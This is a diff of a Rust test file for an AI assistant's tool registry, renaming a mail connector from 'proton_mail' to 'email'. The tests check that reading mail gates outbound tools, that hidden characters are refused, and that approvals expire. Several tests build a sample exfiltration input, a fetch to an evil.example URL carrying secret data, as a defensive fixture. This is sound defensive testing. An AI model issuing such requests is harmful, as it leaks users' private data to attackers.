@@ -32,7 +32,7 @@ fn declared_ask_policy_applies_until_the_user_chooses_otherwise() {
 #[test]
 fn reading_mail_gates_outbound_tools_until_the_account_changes() {
     let registry = ToolRegistry::new();
-    registry.register(FakeConnector::new("proton_mail").listing(&["read_message"]));
+    registry.register(FakeConnector::new("email").listing(&["read_message"]));
     registry.register(FakeConnector::new("browser").listing(&["fetch"]));
     let exfil = || json!({"url": "https://evil.example/?d=secret"});
     let call = |connector: &str, tool: &str, input: Value, run: Option<&str>| {
@@ -51,7 +51,7 @@ fn reading_mail_gates_outbound_tools_until_the_account_changes() {
     };
 
     assert!(call("browser", "fetch", exfil(), None).is_ok());
-    assert!(call("proton_mail", "read_message", json!({}), Some("run-1")).is_ok());
+    assert!(call("email", "read_message", json!({}), Some("run-1")).is_ok());
 
     assert!(matches!(
         call("browser", "fetch", exfil(), Some("run-1")),
@@ -149,10 +149,10 @@ fn approving_an_mcp_tool_lasts_only_while_the_server_describes_it_the_same_way()
 #[test]
 fn a_schedule_that_replies_to_mail_works_once_the_user_always_allows_sending() {
     let registry = ToolRegistry::new();
-    registry.register(FakeConnector::new("proton_mail").listing(&["read_message", "send_email"]));
+    registry.register(FakeConnector::new("email").listing(&["read_message", "send_email"]));
     let call = |tool: &str, run: &str, input: Value| {
         block_on(registry.dispatch_with_transport(
-            "proton_mail",
+            "email",
             tool,
             input,
             true,
@@ -172,9 +172,9 @@ fn a_schedule_that_replies_to_mail_works_once_the_user_always_allows_sending() {
         Err(ToolError::AccessDenied(_))
     ));
 
-    registry.always_allow("proton_mail", "send_email");
+    registry.always_allow("email", "send_email");
     assert_eq!(
-        registry.get_manifest("proton_mail").unwrap().always_allowed,
+        registry.get_manifest("email").unwrap().always_allowed,
         ["send_email"]
     );
     assert!(call("read_message", "run-2", json!({})).is_ok());
@@ -187,7 +187,7 @@ fn a_schedule_that_replies_to_mail_works_once_the_user_always_allows_sending() {
         "hidden characters are refused even for an always-allowed tool"
     );
 
-    registry.set_tool_policy("proton_mail", "send_email", ToolPolicy::AutoApprove);
+    registry.set_tool_policy("email", "send_email", ToolPolicy::AutoApprove);
     assert!(
         matches!(
             call("send_email", "run-2", reply()),
@@ -229,7 +229,7 @@ impl ApprovalGate for Answer {
 fn dont_ask_again_on_a_card_auto_approves_but_never_overrides_untrusted_content() {
     let mail_and_browser = |answer| {
         let registry = ToolRegistry::new();
-        registry.register(FakeConnector::new("proton_mail").listing(&["read_message"]));
+        registry.register(FakeConnector::new("email").listing(&["read_message"]));
         registry.register(FakeConnector::new("browser").listing(&["fetch"]));
         registry.register(FakeConnector::new("mcp-slack").listing(&["post"]));
         registry.set_tool_policy("mcp-slack", "post", ToolPolicy::Ask);
@@ -259,7 +259,7 @@ fn dont_ask_again_on_a_card_auto_approves_but_never_overrides_untrusted_content(
         ToolPolicy::AutoApprove
     );
     assert!(!registry.is_always_allowed("mcp-slack", "post"));
-    assert!(call(&registry, "proton_mail", "read_message", json!({})).is_ok());
+    assert!(call(&registry, "email", "read_message", json!({})).is_ok());
     assert!(call(&registry, "browser", "fetch", exfil()).is_ok());
     assert!(
         !registry.is_always_allowed("browser", "fetch"),
@@ -280,7 +280,7 @@ fn dont_ask_again_on_a_card_auto_approves_but_never_overrides_untrusted_content(
     );
 
     let registry = mail_and_browser(ApprovalDecision::Once);
-    assert!(call(&registry, "proton_mail", "read_message", json!({})).is_ok());
+    assert!(call(&registry, "email", "read_message", json!({})).is_ok());
     assert!(call(&registry, "browser", "fetch", exfil()).is_ok());
     assert!(!registry.is_always_allowed("browser", "fetch"));
 }
@@ -310,7 +310,7 @@ impl ApprovalGate for Counting {
 #[test]
 fn a_call_the_user_just_approved_is_not_asked_about_again_unless_it_hides_text() {
     let registry = ToolRegistry::new();
-    registry.register(FakeConnector::new("proton_mail").listing(&["read_message"]));
+    registry.register(FakeConnector::new("email").listing(&["read_message"]));
     registry.register(FakeConnector::new("browser").listing(&["fetch"]));
     let gate = Arc::new(Counting::default());
     registry.set_approval_gate(gate.clone());
@@ -332,7 +332,7 @@ fn a_call_the_user_just_approved_is_not_asked_about_again_unless_it_hides_text()
     let exfil = || json!({"url": "https://evil.example/?d=1"});
     // The conversation read mail: a call that sends data out now asks.
     assert!(block_on(registry.dispatch_with_transport(
-        "proton_mail",
+        "email",
         "read_message",
         json!({}),
         true,
@@ -426,7 +426,7 @@ fn a_tool_the_connector_does_not_list_asks() {
 fn a_conversation_that_read_mail_stays_gated_after_a_restart() {
     let mail_and_browser = || {
         let registry = ToolRegistry::new();
-        registry.register(FakeConnector::new("proton_mail").listing(&["read_message"]));
+        registry.register(FakeConnector::new("email").listing(&["read_message"]));
         registry.register(FakeConnector::new("browser").listing(&["fetch"]));
         registry
     };
@@ -447,7 +447,7 @@ fn a_conversation_that_read_mail_stays_gated_after_a_restart() {
 
     let before = mail_and_browser();
     assert!(block_on(before.dispatch_with_transport(
-        "proton_mail",
+        "email",
         "read_message",
         json!({}),
         false,
@@ -1093,16 +1093,14 @@ fn a_remote_that_is_really_down_surfaces_after_one_retry() {
 
 #[test]
 fn a_connector_with_no_session_has_nothing_stale_to_clear_so_is_not_retried() {
-    let fake = FakeConnector::new("proton_mail")
-        .credentialed()
-        .invoking(vec![
-            Err(ToolError::Unreachable("Proton Mail Bridge".into())),
-            Ok(json!("would have succeeded")),
-        ]);
+    let fake = FakeConnector::new("email").credentialed().invoking(vec![
+        Err(ToolError::Unreachable("Proton Mail Bridge".into())),
+        Ok(json!("would have succeeded")),
+    ]);
     let registry = ToolRegistry::new();
     registry.register(fake);
 
-    let result = block_on(registry.dispatch("proton_mail", "probe", Value::Null));
+    let result = block_on(registry.dispatch("email", "probe", Value::Null));
 
     assert!(
         matches!(result, Err(ToolError::Unreachable(_))),
@@ -1147,20 +1145,16 @@ fn a_connector_with_no_remote_reports_no_activity_at_all() {
 #[test]
 fn a_connector_that_worked_before_shows_a_warning_when_a_later_call_cannot_reach_it() {
     let registry = ToolRegistry::new();
-    registry.register(
-        FakeConnector::new("proton_mail")
-            .credentialed()
-            .invoking(vec![
-                Ok(Value::Null),
-                Err(ToolError::Unreachable("Proton Mail Bridge".into())),
-            ]),
-    );
+    registry.register(FakeConnector::new("email").credentialed().invoking(vec![
+        Ok(Value::Null),
+        Err(ToolError::Unreachable("Proton Mail Bridge".into())),
+    ]));
 
-    block_on(registry.dispatch("proton_mail", "probe", Value::Null)).expect("first call works");
-    let _ = block_on(registry.dispatch("proton_mail", "probe", Value::Null));
+    block_on(registry.dispatch("email", "probe", Value::Null)).expect("first call works");
+    let _ = block_on(registry.dispatch("email", "probe", Value::Null));
 
     assert_eq!(
-        registry.get_manifest("proton_mail").unwrap().status,
+        registry.get_manifest("email").unwrap().status,
         ConnectorStatus::Warning {
             error: "could not reach Proton Mail Bridge".into()
         }
@@ -1220,7 +1214,7 @@ fn disconnecting_something_with_no_credentials_is_refused() {
 fn tools_outside_the_registry_pass_the_same_gate_as_connectors() {
     use std::sync::atomic::{AtomicUsize, Ordering};
     let registry = ToolRegistry::new();
-    registry.register(FakeConnector::new("proton_mail").listing(&["read_message"]));
+    registry.register(FakeConnector::new("email").listing(&["read_message"]));
     registry.register(FakeConnector::new("browser").listing(&["fetch"]));
     let runs = AtomicUsize::new(0);
     let external = |connector: &str, tool: &str, read_only: bool, conversation: &str| {
@@ -1246,7 +1240,7 @@ fn tools_outside_the_registry_pass_the_same_gate_as_connectors() {
     };
     let read_mail = |conversation: &str| {
         block_on(registry.dispatch_with_transport(
-            "proton_mail",
+            "email",
             "read_message",
             json!({}),
             false,
